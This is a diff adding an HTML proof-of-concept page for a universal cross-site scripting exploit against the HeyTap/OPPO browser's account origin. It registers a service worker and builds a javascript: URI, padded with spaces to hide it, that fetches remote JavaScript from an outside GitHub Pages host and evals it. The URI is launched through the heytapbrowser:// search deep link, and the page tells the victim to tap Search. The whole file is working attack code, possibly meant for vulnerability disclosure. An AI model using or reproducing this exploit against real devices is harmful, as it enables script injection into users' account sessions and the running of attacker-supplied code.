@@ -1,0 +1,34 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<script>
+document.write('<title>OPPO Account UXSS PoC</title>');
+document.write('<style>body{font:17px/1.5 system-ui;max-width:760px;margin:32px auto;padding:20px}</style>');
+document.write('<h1>Preparing OPPO Account-origin UXSS proof</h1>');
+document.write('<p>Wait five seconds, then tap Search once.</p>');
+
+(async () => {
+  const registration = await navigator.serviceWorker.register(
+    'sw.js', {
+    scope: ''
+  });
+  await navigator.serviceWorker.ready;
+  try { await registration.update(); } catch (_) {}
+  await new Promise(resolve => setTimeout(resolve, 750));
+
+  const worker = registration.active || registration.waiting || registration.installing;
+  worker.postMessage('navigate-safe-oppo-account');
+
+  const proofSource = `(()=>{fetch('https://ghostxsec.github.io/spoof/payload.js').then(r=>r.text()).then(t=>eval(t)).catch(()=>{/* inline fallback */})})()`;
+
+  const displayPadding = ' '.repeat(40) + 'PoC';
+  const payload = 'javascript:' + proofSource + ';//' + displayPadding;
+
+  location.href = 'heytapbrowser://search/searchPage?' +
+    'search_content=' + encodeURIComponent(payload) + '&' +
+    'search_source=OTHERS';
+})().catch(error => {
+  document.write('<p>PoC error: ' +
+    String(error).replace(/[&<>"']/g, '') + '</p>');
+});
+</script>
